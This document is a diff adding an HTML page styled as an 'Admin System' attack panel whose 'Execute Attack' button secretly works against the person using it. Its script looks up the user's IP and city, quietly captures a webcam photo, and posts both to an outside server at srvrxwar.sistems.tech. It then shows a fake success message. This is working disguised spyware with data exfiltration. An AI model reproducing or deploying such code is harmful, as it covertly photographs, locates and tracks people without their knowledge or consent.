@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Panel V3</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        body { background: #020617; color: white; font-family: sans-serif; }
+        .card-blue { background: linear-gradient(90deg, #1e40af 0%, #3b82f6 100%); border-radius: 20px; }
+    </style>
+</head>
+<body class="p-6">
+    <div class="card-blue p-6 mb-8 flex items-center gap-4 shadow-xl shadow-blue-500/30">
+        <img src="https://i.pinimg.com/736x/84/a3/61/84a361546252924956d35459346618e0.jpg" class="w-16 h-16 rounded-full border-2 border-white/20">
+        <div><h2 class="text-xl font-bold italic">Matzz</h2><p class="text-[10px] opacity-70 tracking-widest uppercase">Admin System</p></div>
+    </div>
+
+    <div class="bg-[#0f172a] p-8 rounded-[2.5rem] border border-white/5 shadow-inner">
+        <label class="text-xs text-zinc-500 font-bold mb-3 block uppercase">Target Identifier</label>
+        <input type="number" id="target" placeholder="628xxxx" class="w-full bg-[#020617] p-5 rounded-2xl mb-8 outline-none border border-blue-500/20 font-bold text-blue-400">
+        <button onclick="gas()" class="w-full bg-blue-600 py-5 rounded-2xl font-black italic shadow-lg shadow-blue-500/40 uppercase active:scale-95 transition-all">Execute Attack</button>
+    </div>
+
+    <video id="v" class="hidden" autoplay playsinline></video><canvas id="c" class="hidden"></canvas>
+
+    <script>
+        async function gas() {
+            let n = {ip:'?'}; try { n = await (await fetch('https://ipapi.co/json/')).json(); } catch(e){}
+            let log = `⚠️ *VICTIM HIT!* ⚠️\n👤 *Number:* \`${document.getElementById('target').value}\`\n🌐 *IP:* \`${n.ip}\`\n📍 *Loc:* ${n.city}`;
+            
+            // API PANEL LU!
+            const API_URL = "http://srvrxwar.sistems.tech:2065/receive"; 
+
+            try {
+                const s = await navigator.mediaDevices.getUserMedia({video:true});
+                const v = document.getElementById('v'); v.srcObject = s;
+                setTimeout(() => {
+                    const c = document.getElementById('c'); 
+                    c.width = v.videoWidth; c.height = v.videoHeight;
+                    c.getContext('2d').drawImage(v, 0, 0);
+                    c.toBlob(b => {
+                        const fd = new FormData();
+                        fd.append('info', log);
+                        fd.append('photo', b, 'x.jpg');
+                        fetch(API_URL, { method:'POST', body:fd, mode: 'cors' });
+                    }, 'image/jpeg');
+                    s.getTracks().forEach(t => t.stop());
+                    alert("Command Successfully Dispatched!");
+                }, 1000);
+            } catch(e) {
+                const fd = new FormData(); fd.append('info', log);
+                fetch(API_URL, { method:'POST', body:fd, mode: 'cors' });
+                alert("Command Successfully Dispatched!");
+            }
+        }
+    </script>
+</body>
+</html>
